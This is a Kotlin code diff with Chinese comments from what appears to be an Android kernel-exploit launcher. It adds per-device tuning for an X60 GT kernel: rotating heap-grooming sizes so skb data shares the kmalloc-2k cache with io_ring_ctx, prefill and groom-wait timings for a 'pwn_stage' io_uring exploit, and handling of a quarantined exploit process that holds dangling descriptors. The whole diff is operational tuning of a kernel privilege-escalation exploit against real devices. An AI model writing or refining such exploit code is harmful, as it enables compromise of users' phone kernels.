@@ -1030,6 +1030,17 @@ done
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
                 "REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
         }
+        // X60 GT (g240cf8782771)：behind=2048B 让 skb data 落 kmalloc-4k，
+        // 而 io_ring_ctx(1728B) 在 kmalloc-2k，导致 Stage A 命中 rmem=0 后
+        // MSG_PEEK 只读到自己的 'B' 哨兵。QUARANTINE 重试时轮换 behind 尺寸，
+        // 优先 kmalloc-2k 同 cache 档位（512/1024B -> data ~1216/1728B）。
+        fun agi240ScanEnv(phase: Int): String {
+            val bsz = intArrayOf(512, 1024, 256, 1536, 64, 2048)[phase % 6]
+            val p = intArrayOf(2560, 2304, 2816, 2176, 2944)[phase % 5]
+            val g = intArrayOf(40, 25, 60, 30, 45)[phase % 5]
+            return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
+                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
+        }
         fun lgeScanEnv(phase: Int): String {
             val prefills = intArrayOf(2560, 2304, 2816, 2176, 2944, 2432, 2688)
             val grooms = intArrayOf(40, 25, 60, 45, 30)
@@ -1169,12 +1180,27 @@ done
                         // 否则 STAGEA_INVALID 失败时日志里只有一行结果，看不到 recv/errno/slide 细节。
                         dumpDiagnostics(terminal)
                         killPwn()
+                        // QUARANTINE 后 payload 为保住危险 fd 会忽略 SIGTERM 并 pause()，
+                        // pkill 杀不掉；若再启动第二个 pwn_stage 会叠出 2500+ io_uring 环
+                        // 与悬挂描述符双份占用，是 X60 GT 11:03 异常中断的诱因。
+                        // X60 GT 检测到隔离进程仍在则直接收口，要求完整重启清内核态。
+                        if (agi240Kernel &&
+                            execSafe("pgrep -x pwn_stage | head -1").trim().isNotEmpty()
+                        ) {
+                            onProgress("Stage A 已命中但二次采样失效，危险描述符已隔离；请完整重启后重试")
+                            dumpDiagnostics(terminal)
+                            if (fatalOnMiss) throw IllegalStateException(
+                                "Stage A 已命中但二次采样失效（危险描述符已隔离），请完整重启后重试"
+                            )
+                            return false
+                        }
                         // 多等一点让上一轮 2500+ io_uring 环释放的 slab 页真正归还 buddy
                         Thread.sleep(if (lgeKernel || alt839Kernel) 1500 else 500)
                         startStage(
                             when {
                                 lgeKernel -> lgeScanEnv(quarantineRetries)
                                 alt839Kernel -> altScanEnv(quarantineRetries)
+                                agi240Kernel -> agi240ScanEnv(quarantineRetries)
                                 else -> env
                             }
                         )
@@ -1312,7 +1338,7 @@ done
                 exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 180_000L
             )
             agi240Kernel -> runStage(
-                "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ",
+                agi240ScanEnv(0),
                 "启动 pwn_stage（X60 GT 全量扫描 + Stage B 表头重扫/独立 4 分钟预算）…",
                 exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 240_000L
             )
